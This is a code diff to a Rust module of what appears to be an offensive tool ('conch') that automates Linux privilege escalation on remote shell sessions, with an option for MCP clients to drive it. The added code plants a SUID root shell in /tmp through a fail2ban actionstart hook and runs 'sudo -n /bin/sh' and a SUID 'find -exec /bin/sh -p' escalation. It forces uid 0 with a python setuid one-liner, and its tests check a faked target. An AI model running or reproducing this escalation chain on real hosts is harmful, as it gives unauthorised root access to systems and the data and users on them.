@@ -9,6 +9,7 @@
 //! capability, writable-file and group techniques. Every attempt is recorded (command,
 //! status, duration, proof) so the caller can show exactly what was tried.
 
+use std::sync::Arc;
 use std::time::{Duration, Instant};
 
 use serde::{Deserialize, Serialize};
@@ -19,10 +20,18 @@ use crate::util::now_unix;
 
 /// Default per-attempt timeout for the verification command (ms).
 pub const DEFAULT_VERIFY_TIMEOUT_MS: u64 = 8_000;
-/// Default timeout used to fire a root-shell command (ms); it is expected to time out.
-pub const DEFAULT_ROOTIFY_TIMEOUT_MS: u64 = 1_500;
+/// Default timeout used to fire a root-shell command (ms). A rootify command that leaves a
+/// shell running never returns, so this is pure wait time on the happy path: kept short
+/// because the follow-up `id` check queues behind the command until the new shell is up.
+pub const DEFAULT_ROOTIFY_TIMEOUT_MS: u64 = 350;
 /// Default maximum number of exploit commands executed.
 pub const DEFAULT_MAX_ATTEMPTS: usize = 40;
+/// Timeout for the `setuid(0)` normalisation commands (they exec a shell and never return).
+const FIX_TIMEOUT_MS: u64 = 300;
+
+/// Progress callback used by [`EscalateOptions::on_step`]: receives a short human label before
+/// every step (enumeration checks, each exploit attempt, rootify, normalisation, TTY upgrade).
+pub type StepCallback = Arc<dyn Fn(&str) + Send + Sync>;
 
 /// One executed exploit attempt.
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
@@ -65,11 +74,25 @@ pub struct Escalation {
 }
 
 /// Tuning knobs for [`escalate`].
-#[derive(Debug, Clone)]
+#[derive(Clone)]
 pub struct EscalateOptions {
     pub verify_timeout_ms: u64,
     pub rootify_timeout_ms: u64,
     pub max_attempts: usize,
+    /// Optional progress hook (see [`StepCallback`]). The CLI wires it to a spinner so every
+    /// action shows a live timer; library callers (MCP, --auto-root) leave it `None`.
+    pub on_step: Option<StepCallback>,
+}
+
+impl std::fmt::Debug for EscalateOptions {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_struct("EscalateOptions")
+            .field("verify_timeout_ms", &self.verify_timeout_ms)
+            .field("rootify_timeout_ms", &self.rootify_timeout_ms)
+            .field("max_attempts", &self.max_attempts)
+            .field("on_step", &self.on_step.is_some())
+            .finish()
+    }
 }
 
 impl Default for EscalateOptions {
@@ -78,6 +101,16 @@ impl Default for EscalateOptions {
             verify_timeout_ms: DEFAULT_VERIFY_TIMEOUT_MS,
             rootify_timeout_ms: DEFAULT_ROOTIFY_TIMEOUT_MS,
             max_attempts: DEFAULT_MAX_ATTEMPTS,
+            on_step: None,
+        }
+    }
+}
+
+impl EscalateOptions {
+    /// Report the current step to the progress hook, if any.
+    fn step(&self, label: &str) {
+        if let Some(cb) = &self.on_step {
+            cb(label);
         }
     }
 }
@@ -222,19 +255,23 @@ fn sudo_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
                      printf '[Definition]\\n' > $d/filter.d/conchpwn.conf; "
                 )
             };
-            // The proof file is removed and re-created by root inside actionstart: with
-            // fs.protected_regular (default on Ubuntu/Debian) root cannot overwrite a file the
-            // user created in sticky /tmp. The user only clears a previous (user-owned) copy.
+            // What root runs (actionstart): write the `id` proof and plant the SUID shell. The
+            // proof is removed and re-created by root because fs.protected_regular (default on
+            // Ubuntu/Debian) stops root overwriting a user-owned file in sticky /tmp; the SUID
+            // shell is built under a temp name and renamed into place so an earlier root-owned
+            // copy is replaced atomically (no "Text file busy" while it is being executed).
+            const PLANT: &str = "rm -f /tmp/.conch-f2b-proof; id > /tmp/.conch-f2b-proof 2>&1; chmod 666 /tmp/.conch-f2b-proof; rm -f /tmp/.conch-rootsh.new; cp /bin/bash /tmp/.conch-rootsh.new 2>/dev/null || cp /bin/sh /tmp/.conch-rootsh.new; chmod 4755 /tmp/.conch-rootsh.new; mv -f /tmp/.conch-rootsh.new /tmp/.conch-rootsh";
             let verify = format!(
                 "{}rm -f /tmp/.conch-f2b-proof 2>/dev/null; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -s /tmp/.conch-f2b-proof ] && [ $i -lt 40 ]; do sleep 0.1; i=$((i+1)); done; cat /tmp/.conch-f2b-proof 2>/dev/null",
-                conf("rm -f /tmp/.conch-f2b-proof; id > /tmp/.conch-f2b-proof 2>&1; chmod 666 /tmp/.conch-f2b-proof")
+                conf(PLANT)
             );
-            // actionstart builds the SUID shell under a temp name and renames it into place, so a
-            // root-owned /tmp/.conch-rootsh left by an earlier run is replaced atomically (no
-            // "Text file busy" when the old copy is being executed, no sticky-/tmp unlink problem).
+            // The verify restart already planted /tmp/.conch-rootsh through actionstart, so
+            // rootify normally just execs it (no second fail2ban restart). Only when it is
+            // missing (e.g. the proof came from a stale file on a rerun) restart fail2ban once
+            // more to plant it.
             let rootify = format!(
-                "{}{p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -u /tmp/.conch-rootsh ] && [ $i -lt 60 ]; do sleep 0.1; i=$((i+1)); done; if [ -u /tmp/.conch-rootsh ]; then exec /tmp/.conch-rootsh -p; fi",
-                conf("rm -f /tmp/.conch-rootsh.new; cp /bin/bash /tmp/.conch-rootsh.new 2>/dev/null || cp /bin/sh /tmp/.conch-rootsh.new; chmod 4755 /tmp/.conch-rootsh.new; mv -f /tmp/.conch-rootsh.new /tmp/.conch-rootsh")
+                "i=0; while [ ! -u /tmp/.conch-rootsh ] && [ $i -lt 12 ]; do sleep 0.1; i=$((i+1)); done; if [ ! -u /tmp/.conch-rootsh ]; then {}{p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -u /tmp/.conch-rootsh ] && [ $i -lt 60 ]; do sleep 0.1; i=$((i+1)); done; fi; if [ -u /tmp/.conch-rootsh ]; then exec /tmp/.conch-rootsh -p; fi",
+                conf(PLANT)
             );
             Some((verify, Some(rootify)))
         }
@@ -621,8 +658,23 @@ pub async fn escalate_with_report(
     if !escalation_needs_retry(&first, report) {
         return Ok(first);
     }
-    let fresh = privesc::enumerate(client, session, None).await?;
-    let second = escalate_with_report_once(client, session, &fresh, opts).await?;
+    opts.step("retrying with a fresh full enumeration");
+    let on_step = opts
+        .on_step
+        .as_deref()
+        .map(|cb| cb as &(dyn Fn(&str) + Send + Sync));
+    let fresh = privesc::enumerate_watched(client, session, None, on_step).await?;
+    let second = run_plan(
+        client,
+        session,
+        &fresh,
+        opts,
+        &[],
+        Vec::new(),
+        Vec::new(),
+        true,
+    )
+    .await?;
     if second.root || second.attempts.len() >= first.attempts.len() {
         Ok(second)
     } else {
@@ -637,13 +689,48 @@ async fn escalate_with_report_once(
     report: &EnumReport,
     opts: &EscalateOptions,
 ) -> Result<Escalation, String> {
+    run_plan(
+        client,
+        session,
+        report,
+        opts,
+        &[],
+        Vec::new(),
+        Vec::new(),
+        true,
+    )
+    .await
+}
+
+/// Run the exploit plan derived from `report`, skipping candidates whose verify command is in
+/// `already_tried` (tried in an earlier phase). `attempts` / `notes` carry earlier phases'
+/// results so the final report lists every attempt in order. `final_pass` controls whether the
+/// "nothing tried / stopped after N" notes are added (intermediate phases of [`escalate`] stay
+/// quiet because another phase follows).
+#[allow(clippy::too_many_arguments)]
+async fn run_plan(
+    client: &ControlClient,
+    session: &str,
+    report: &EnumReport,
+    opts: &EscalateOptions,
+    already_tried: &[String],
+    mut attempts: Vec<Attempt>,
+    mut notes: Vec<String>,
+    final_pass: bool,
+) -> Result<Escalation, String> {
     let user_before = report.summary.user.clone();
     let plan = build_plan(report);
-    let mut attempts: Vec<Attempt> = Vec::new();
-    let mut notes: Vec<String> = Vec::new();
     let max = opts.max_attempts.max(1);
+    let budget = max.saturating_sub(attempts.len());
+    let pending: Vec<&Exploit> = plan
+        .iter()
+        .filter(|ex| !already_tried.iter().any(|t| t == &ex.verify))
+        .collect();
+    let total_pending = pending.len();
+    let tried_here = total_pending.min(budget);
 
-    for (idx, ex) in plan.iter().take(max).enumerate() {
+    for ex in pending.into_iter().take(budget) {
+        opts.step(&format!("trying {} [{}]", ex.title, ex.vector));
         let started = Instant::now();
         let run = match client
             .run(session, &ex.verify, Some(opts.verify_timeout_ms))
@@ -662,7 +749,7 @@ async fn escalate_with_report_once(
             "failed"
         };
         let attempt = Attempt {
-            rank: (idx + 1) as u32,
+            rank: (attempts.len() + 1) as u32,
             vector: ex.vector.clone(),
             title: ex.title.clone(),
             command: ex.verify.clone(),
@@ -680,38 +767,57 @@ async fn escalate_with_report_once(
             let mut session_root = false;
             let mut real_root = false;
             if let Some(rootify) = &ex.rootify {
+                opts.step(&format!(
+                    "root proven by {} · spawning the root shell",
+                    ex.title
+                ));
                 // The root-shell command normally does not return (it leaves a shell reading
-                // the session), so a timeout here is expected and fine.
+                // the session), so a short timeout here is expected and fine.
                 let _ = client
                     .run(session, rootify, Some(opts.rootify_timeout_ms))
                     .await;
-                for _ in 0..3 {
-                    tokio::time::sleep(Duration::from_millis(200)).await;
+                // The `id` Run queues behind the rootify command and is only answered once the
+                // new shell is reading the session, so the first check needs no sleep.
+                opts.step("waiting for the root shell to answer");
+                for attempt in 0..3 {
+                    if attempt > 0 {
+                        tokio::time::sleep(Duration::from_millis(150)).await;
+                    }
                     let (euid, real) = id_root_state(client, session).await;
                     if euid {
                         session_root = true;
                         real_root = real;
-                        if real {
-                            break;
-                        }
+                        break;
                     }
                 }
                 // SUID shells often keep the caller's real uid (`uid=1000 euid=0`). Normalise to a
                 // full uid=0 shell when an interpreter is available on the target.
                 if session_root && !real_root {
                     for fix in REAL_ROOT_FIXES {
+                        let tool = fix.split_whitespace().next().unwrap_or("helper");
+                        opts.step(&format!(
+                            "root shell has euid 0 only · normalising to uid 0 ({tool})"
+                        ));
                         let _ = client
-                            .run(session, fix, Some(opts.rootify_timeout_ms))
+                            .run(
+                                session,
+                                fix,
+                                Some(opts.rootify_timeout_ms.min(FIX_TIMEOUT_MS)),
+                            )
                             .await;
-                        for _ in 0..2 {
-                            tokio::time::sleep(Duration::from_millis(150)).await;
+                        let mut fixed = false;
+                        for attempt in 0..2 {
+                            if attempt > 0 {
+                                tokio::time::sleep(Duration::from_millis(150)).await;
+                            }
                             let (euid, real) = id_root_state(client, session).await;
                             if euid && real {
                                 real_root = true;
+                                fixed = true;
                                 break;
                             }
                         }
-                        if real_root {
+                        if fixed {
                             break;
                         }
                     }
@@ -734,6 +840,7 @@ async fn escalate_with_report_once(
             // Give the root shell the same full-TTY treatment as a normal session: run the
             // handler's PTY upgrade inside the freshly spawned root shell.
             let root_tty = if session_root {
+                opts.step("upgrading the root shell to a full TTY");
                 ensure_root_tty(client, session, &mut notes).await
             } else {
                 false
@@ -752,16 +859,18 @@ async fn escalate_with_report_once(
         }
     }
 
-    if plan.len() > max {
-        notes.push(format!(
-            "stopped after {max} of {} candidate(s) — raise --max-attempts to try the rest",
-            plan.len()
-        ));
-    }
-    if plan.is_empty() {
-        notes.push(
-            "enumeration found no auto-exploitable vector (NOPASSWD sudo, exploitable SUID, cap_setuid interpreter, writable /etc/passwd or sudoers, docker group)".into(),
-        );
+    if final_pass {
+        if tried_here < total_pending {
+            notes.push(format!(
+                "stopped after {max} of {} candidate(s) — raise --max-attempts to try the rest",
+                attempts.len() + total_pending - tried_here
+            ));
+        }
+        if attempts.is_empty() {
+            notes.push(
+                "enumeration found no auto-exploitable vector (NOPASSWD sudo, exploitable SUID, cap_setuid interpreter, writable /etc/passwd or sudoers, docker group)".into(),
+            );
+        }
     }
     Ok(Escalation {
         session: session.to_string(),
@@ -776,18 +885,31 @@ async fn escalate_with_report_once(
     })
 }
 
-/// Autonomous escalation: check whether the session is already root, enumerate, execute the
-/// exploit plan and try to leave the session as a root shell.
+/// Checks that are cheap and cover every plan vector except SUID: sudo rules, capabilities,
+/// writable files/dirs and group membership (docker). `conch root` runs these first; the
+/// filesystem-wide SUID/SGID scan (phase 2) only runs when they did not produce root.
+const FAST_CHECKS: [&str; 4] = ["identity", "sudo", "capabilities", "writable"];
+
+/// Autonomous escalation: check whether the session is already root, then get root by the
+/// fastest route available.
+///
+/// Phase 1 runs only the cheap plan checks (sudo rules, capabilities, writable files, groups)
+/// and tries their exploits — sudo is usually instant. Only when phase 1 does not get root does
+/// phase 2 run the slow SUID/SGID filesystem scan and try those candidates. The first candidate
+/// that proves root wins and nothing else is tried; the full 13-check analysis is what
+/// `conch analyze` is for.
 pub async fn escalate(
     client: &ControlClient,
     session: &str,
     opts: &EscalateOptions,
 ) -> Result<Escalation, String> {
+    opts.step("checking whether the session is already root");
     // Already root? (`id` prints uid=0(root) ...).
     if let Ok(run) = client.run(session, "id", Some(4_000)).await {
         if !run.timed_out && run.output.lines().any(|l| l.trim().starts_with("uid=0(")) {
             let mut notes = vec!["session is already uid 0 (root)".to_string()];
             // Already root — still give the shell the full-TTY treatment.
+            opts.step("upgrading the root shell to a full TTY");
             let root_tty = ensure_root_tty(client, session, &mut notes).await;
             return Ok(Escalation {
                 session: session.to_string(),
@@ -802,8 +924,79 @@ pub async fn escalate(
             });
         }
     }
-    let report = privesc::enumerate(client, session, None).await?;
-    escalate_with_report(client, session, &report, opts).await
+
+    let on_step = opts
+        .on_step
+        .as_deref()
+        .map(|cb| cb as &(dyn Fn(&str) + Send + Sync));
+
+    // Phase 1 — cheap checks only (no filesystem-wide find).
+    opts.step("phase 1/2 · checking sudo rules, capabilities, writable files");
+    let fast_checks: Vec<String> = FAST_CHECKS.iter().map(|s| s.to_string()).collect();
+    let mut report =
+        privesc::enumerate_watched(client, session, Some(fast_checks), on_step).await?;
+    let mut esc = run_plan(
+        client,
+        session,
+        &report,
+        opts,
+        &[],
+        Vec::new(),
+        Vec::new(),
+        false,
+    )
+    .await?;
+    if esc.root {
+        return Ok(esc);
+    }
+    let tried: Vec<String> = esc.attempts.iter().map(|a| a.command.clone()).collect();
+
+    // Phase 2 — SUID/SGID scan, only because phase 1 did not get root.
+    opts.step("phase 2/2 · scanning SUID/SGID binaries");
+    let suid_report =
+        privesc::enumerate_watched(client, session, Some(vec!["suid".into()]), on_step).await?;
+    report.checks.extend(suid_report.checks);
+    report.summary.suid_bins = suid_report.summary.suid_bins;
+    report.summary.sgid_bins = suid_report.summary.sgid_bins;
+
+    esc = run_plan(
+        client,
+        session,
+        &report,
+        opts,
+        &tried,
+        std::mem::take(&mut esc.attempts),
+        std::mem::take(&mut esc.notes),
+        true,
+    )
+    .await?;
+    if esc.root {
+        return Ok(esc);
+    }
+
+    // Cold/slow target fallback: a plan check timed out or every candidate timed out — run one
+    // fresh full enumeration and retry the plan from the top.
+    let all_timed_out =
+        !esc.attempts.is_empty() && esc.attempts.iter().all(|a| a.status == "timeout");
+    if report_is_incomplete(&report) || all_timed_out {
+        opts.step("retrying with a fresh full enumeration");
+        let full = privesc::enumerate_watched(client, session, None, on_step).await?;
+        let retry = run_plan(
+            client,
+            session,
+            &full,
+            opts,
+            &[],
+            esc.attempts.clone(),
+            esc.notes.clone(),
+            true,
+        )
+        .await?;
+        if retry.root || retry.attempts.len() >= esc.attempts.len() {
+            esc = retry;
+        }
+    }
+    Ok(esc)
 }
 
 /// Human-readable rendering of an escalation run for the CLI / MCP text content.
@@ -1118,6 +1311,233 @@ mod tests {
         assert!(plan[..idx]
             .iter()
             .all(|e| e.title.starts_with("sudo ") && e.title.contains("generic")));
+    }
+
+    /// Fake control API for escalation tests: canned outputs per command, records every command
+    /// it saw, and flips the simulated session to euid-root / full-root when rootify commands run.
+    async fn fake_escalation_server(
+        sudo_all: bool,
+        suid_find: bool,
+    ) -> (
+        String,
+        std::sync::Arc<std::sync::Mutex<Vec<String>>>,
+        tokio::task::JoinHandle<()>,
+    ) {
+        use crate::protocol::{ControlRequest, ControlResponse, RunResult};
+        use tokio::io::{AsyncBufReadExt, AsyncWriteExt, BufReader};
+        use tokio::net::TcpListener;
+        let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let addr = listener.local_addr().unwrap().to_string();
+        let seen: std::sync::Arc<std::sync::Mutex<Vec<String>>> = Default::default();
+        let seen_task = seen.clone();
+        let handle = tokio::spawn(async move {
+            let mut full_root = false;
+            let mut euid_root = false;
+            loop {
+                let Ok((stream, _)) = listener.accept().await else {
+                    break;
+                };
+                let (rd, mut wr) = stream.into_split();
+                let mut lines = BufReader::new(rd).lines();
+                while let Ok(Some(line)) = lines.next_line().await {
+                    let req: ControlRequest = match serde_json::from_str(&line) {
+                        Ok(r) => r,
+                        Err(_) => break,
+                    };
+                    let resp = match req {
+                        ControlRequest::Run {
+                            session, command, ..
+                        } => {
+                            seen_task
+                                .lock()
+                                .unwrap_or_else(|p| p.into_inner())
+                                .push(command.clone());
+                            let ok = |out: &str, timed_out: bool| {
+                                ControlResponse::ok(
+                                    serde_json::to_value(RunResult {
+                                        session: session.clone(),
+                                        command: command.clone(),
+                                        output: out.to_string(),
+                                        duration_ms: 1,
+                                        timed_out,
+                                    })
+                                    .unwrap(),
+                                )
+                            };
+                            let resp = if command == "id" {
+                                if full_root {
+                                    ok("uid=0(root) gid=0(root) groups=0(root)", false)
+                                } else if euid_root {
+                                    ok(
+                                        "uid=1000(bob) gid=1000(bob) euid=0(root) groups=1000(bob)",
+                                        false,
+                                    )
+                                } else {
+                                    ok("uid=1000(bob) gid=1000(bob) groups=1000(bob)", false)
+                                }
+                            } else if command.contains("=== id ===") {
+                                ok(
+                                    "=== id ===\nuid=1000(bob) gid=1000(bob) groups=1000(bob)\n=== whoami ===\nbob\n=== groups ===\nbob\n",
+                                    false,
+                                )
+                            } else if command.contains("=== sudo_version ===") {
+                                let list = if sudo_all {
+                                    "User bob may run the following commands:\n    (ALL) NOPASSWD: ALL\n"
+                                } else {
+                                    "sudo: a password is required\n"
+                                };
+                                ok(
+                                    &format!(
+                                        "=== sudo_version ===\nSudo version 1.9.9\n=== sudo_list ===\n{list}=== sudoers_d ===\n"
+                                    ),
+                                    false,
+                                )
+                            } else if command.contains("=== getcap ===") {
+                                ok("=== getcap ===\n=== cap_self ===\n", false)
+                            } else if command.contains("=== writable_etc ===") {
+                                ok("=== writable_etc ===\n=== writable_dirs ===\n", false)
+                            } else if command.contains("=== suid ===") {
+                                if suid_find {
+                                    ok("=== suid ===\n/usr/bin/find\n=== sgid ===\n", false)
+                                } else {
+                                    ok("=== suid ===\n=== sgid ===\n", false)
+                                }
+                            } else if command == "sudo -n id" {
+                                if sudo_all {
+                                    ok("uid=0(root) gid=0(root) groups=0(root)", false)
+                                } else {
+                                    ok("", false)
+                                }
+                            } else if command == "sudo -n /bin/sh" {
+                                // The root shell replaces the session shell and never returns.
+                                full_root = true;
+                                ok("", true)
+                            } else if command.contains("-exec id") {
+                                ok(
+                                    "uid=1000(bob) gid=1000(bob) euid=0(root) groups=1000(bob)",
+                                    false,
+                                )
+                            } else if command.contains("-exec /bin/sh -p") {
+                                // SUID find leaves an euid-root shell reading the session.
+                                euid_root = true;
+                                ok("", true)
+                            } else if command
+                                .starts_with("python3 -c 'import os;os.setgid(0);os.setuid(0)")
+                            {
+                                full_root = true;
+                                ok("", true)
+                            } else {
+                                ok("", false)
+                            };
+                            resp
+                        }
+                        ControlRequest::Upgrade { .. } => ControlResponse::ok(
+                            serde_json::json!({"tty": true, "upgraded": true, "shell": "pty"}),
+                        ),
+                        _ => ControlResponse::err("not needed"),
+                    };
+                    let mut out = serde_json::to_string(&resp).unwrap();
+                    out.push('\n');
+                    if wr.write_all(out.as_bytes()).await.is_err() {
+                        break;
+                    }
+                }
+            }
+        });
+        (addr, seen, handle)
+    }
+
+    #[tokio::test]
+    async fn fast_path_tries_sudo_first_and_skips_the_suid_scan() {
+        let (addr, seen, server) = fake_escalation_server(true, true).await;
+        let client = crate::client::ControlClient::new(addr);
+        let steps: std::sync::Arc<std::sync::Mutex<Vec<String>>> = Default::default();
+        let steps_cb = steps.clone();
+        let opts = EscalateOptions {
+            on_step: Some(std::sync::Arc::new(move |label: &str| {
+                steps_cb
+                    .lock()
+                    .unwrap_or_else(|p| p.into_inner())
+                    .push(label.to_string())
+            })),
+            ..Default::default()
+        };
+        let esc = escalate(&client, "s1", &opts).await.unwrap();
+        server.abort();
+        assert!(esc.root && esc.session_root && esc.root_tty, "{esc:?}");
+        assert_eq!(
+            esc.method.as_ref().map(|m| m.title.as_str()),
+            Some("sudo id (generic)")
+        );
+        assert_eq!(
+            esc.attempts.len(),
+            1,
+            "must stop after the first working method: {:?}",
+            esc.attempts
+        );
+        let cmds = seen.lock().unwrap_or_else(|p| p.into_inner()).clone();
+        assert!(
+            !cmds.iter().any(|c| c.contains("=== suid ===")),
+            "SUID scan must not run when sudo already worked: {cmds:?}"
+        );
+        assert!(
+            !cmds
+                .iter()
+                .any(|c| c.contains("=== uname ===") || c.contains("=== cron_listing ===")),
+            "full-analysis checks must not run for conch root: {cmds:?}"
+        );
+        assert!(cmds.iter().any(|c| c.contains("=== sudo_version ===")));
+        assert!(cmds.iter().any(|c| c == "sudo -n id"));
+        assert!(cmds.iter().any(|c| c == "sudo -n /bin/sh"));
+        // The progress hook saw each step (spinner labels).
+        let steps = steps.lock().unwrap_or_else(|p| p.into_inner()).clone();
+        assert!(
+            steps.iter().any(|s| s.contains("trying sudo id (generic)")),
+            "{steps:?}"
+        );
+        assert!(steps.iter().any(|s| s.contains("full TTY")), "{steps:?}");
+        assert!(steps.iter().any(|s| s.contains("phase 1/2")), "{steps:?}");
+        assert!(
+            !steps.iter().any(|s| s.contains("phase 2/2")),
+            "phase 2 label must not appear when phase 1 rooted: {steps:?}"
+        );
+    }
+
+    #[tokio::test]
+    async fn suid_only_target_is_rooted_in_phase_two_and_normalised() {
+        let (addr, seen, server) = fake_escalation_server(false, true).await;
+        let client = crate::client::ControlClient::new(addr);
+        let opts = EscalateOptions::default();
+        let esc = escalate(&client, "s1", &opts).await.unwrap();
+        server.abort();
+        assert!(esc.root && esc.session_root && esc.root_tty, "{esc:?}");
+        assert_eq!(
+            esc.method.as_ref().map(|m| m.title.as_str()),
+            Some("SUID find")
+        );
+        let cmds = seen.lock().unwrap_or_else(|p| p.into_inner()).clone();
+        assert!(cmds.iter().any(|c| c.contains("=== suid ===")));
+        // Each phase ran its checks exactly once (no full re-enumeration on the happy path).
+        assert_eq!(
+            cmds.iter().filter(|c| c.contains("=== suid ===")).count(),
+            1,
+            "{cmds:?}"
+        );
+        assert_eq!(
+            cmds.iter()
+                .filter(|c| c.contains("=== sudo_version ==="))
+                .count(),
+            1,
+            "{cmds:?}"
+        );
+        assert!(
+            !cmds.iter().any(|c| c.contains("=== uname ===")),
+            "full-analysis checks must not run for conch root: {cmds:?}"
+        );
+        // The euid-only shell was normalised to a real uid-0 shell.
+        assert!(cmds
+            .iter()
+            .any(|c| c.starts_with("python3 -c 'import os;os.setgid(0);os.setuid(0)")));
     }
 
     #[test]
